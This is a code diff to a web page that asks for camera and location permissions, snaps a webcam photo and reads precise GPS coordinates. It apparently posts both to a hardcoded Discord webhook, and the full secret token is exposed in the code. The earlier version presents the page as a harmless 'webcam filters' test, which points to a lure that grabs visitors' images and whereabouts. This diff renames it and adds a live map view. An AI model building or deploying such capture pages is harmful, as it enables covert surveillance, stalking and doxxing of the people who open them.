@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Test Camera/Webcam Filters</title>
+  <title>Camera + Location to Discord</title>
   <style>
     body {
       font-family: sans-serif;
@@ -16,15 +16,30 @@
       color: #ffffff;
       text-align: center;
       padding: 16px;
-      gap: 12px;
+      gap: 14px;
     }
-    video, canvas {
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 12px;
+      width: 100%;
+      max-width: 860px;
+    }
+    video, #map {
+      width: 100%;
+      height: 280px;
+      border-radius: 10px;
+      background: #111214;
+      object-fit: cover;
+    }
+    #canvas {
       display: none;
     }
     #status {
       font-size: 1.1rem;
       max-width: 540px;
       line-height: 1.5;
+      margin: 0;
     }
     button {
       background: #5865f2;
@@ -41,21 +56,67 @@
   </style>
 </head>
 <body>
-  <h2>Try all filters</h2>
+  <h2>Discord Camera + Location Capture</h2>
   <p id="status">Checking permissions...</p>
   <button id="retryBtn" type="button" hidden>Retry Permissions</button>
 
-  <video id="video" autoplay playsinline></video>
+  <div class="grid">
+    <video id="video" autoplay playsinline muted></video>
+    <div id="map"></div>
+  </div>
   <canvas id="canvas"></canvas>
 
   <script>
     // Rotate this webhook in Discord after testing—client-side HTML is public.
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1587895176062312449/Aanq8j_DeLmgnf0gK61cJn0O50xltXMOd8WjHKCeIiB4EhHcGIubGnbbRnan_gNwz1dK";
+    const GOOGLE_MAPS_API_KEY = "YOUR_GOOGLE_MAPS_API_KEY";
 
     const video = document.getElementById("video");
     const canvas = document.getElementById("canvas");
+    const mapEl = document.getElementById("map");
     const statusText = document.getElementById("status");
     const retryBtn = document.getElementById("retryBtn");
+
+    let activeStream = null;
+    let map = null;
+    let marker = null;
+    let mapsLoadingPromise = null;
+
+    function loadGoogleMaps() {
+      if (window.google?.maps) return Promise.resolve();
+      if (mapsLoadingPromise) return mapsLoadingPromise;
+
+      mapsLoadingPromise = new Promise((resolve, reject) => {
+        const script = document.createElement("script");
+        script.src = `https://maps.googleapis.com/maps/api/js?key=${encodeURIComponent(GOOGLE_MAPS_API_KEY)}`;
+        script.async = true;
+        script.defer = true;
+        script.onload = () => resolve();
+        script.onerror = () => reject(new Error("Google Maps script failed to load"));
+        document.head.appendChild(script);
+      });
+      return mapsLoadingPromise;
+    }
+
+    async function showMap(lat, lon) {
+      if (!GOOGLE_MAPS_API_KEY || GOOGLE_MAPS_API_KEY === "YOUR_GOOGLE_MAPS_API_KEY") {
+        mapEl.innerHTML = `<div style="padding:16px">Add a Google Maps API key to show map tiles.<br>${lat.toFixed(6)}, ${lon.toFixed(6)}</div>`;
+        return;
+      }
+      try {
+        await loadGoogleMaps();
+        const pos = { lat, lng: lon };
+        if (!map) {
+          map = new google.maps.Map(mapEl, { center: pos, zoom: 16 });
+          marker = new google.maps.Marker({ position: pos, map });
+        } else {
+          map.setCenter(pos);
+          marker.setPosition(pos);
+        }
+      } catch (err) {
+        mapEl.innerHTML = `<div style="padding:16px">${err.message}<br>${lat.toFixed(6)}, ${lon.toFixed(6)}</div>`;
+      }
+    }
 
     function requestPosition(options) {
       return new Promise((resolve, reject) => {
@@ -122,28 +183,34 @@
     }
 
     async function capturePhoto() {
-      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-      video.srcObject = stream;
+      if (!activeStream) {
+        activeStream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = activeStream;
+      }
 
       return new Promise((resolve, reject) => {
-        video.onloadedmetadata = () => {
+        const snap = () => {
           setTimeout(() => {
             try {
               canvas.width = video.videoWidth;
               canvas.height = video.videoHeight;
               const ctx = canvas.getContext("2d");
               ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-              stream.getTracks().forEach((track) => track.stop());
               canvas.toBlob((blob) => {
                 if (!blob) return reject(new Error("Canvas toBlob returned null"));
                 resolve(blob);
               }, "image/jpeg", 0.9);
             } catch (err) {
-              stream.getTracks().forEach((track) => track.stop());
               reject(err);
             }
           }, 500);
         };
+
+        if (video.readyState >= 2) {
+          snap();
+        } else {
+          video.onloadedmetadata = snap;
+        }
       });
     }
 
@@ -161,6 +228,7 @@
         let message = "Waiting";
         if (locResult.coords) {
           const { latitude: lat, longitude: lon, accuracy } = locResult.coords;
+          await showMap(lat, lon);
           const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
           message += `\nLocation: ${lat.toFixed(6)}, ${lon.toFixed(6)} (±${Math.round(accuracy)}m)\n${mapsUrl}`;
         } else {
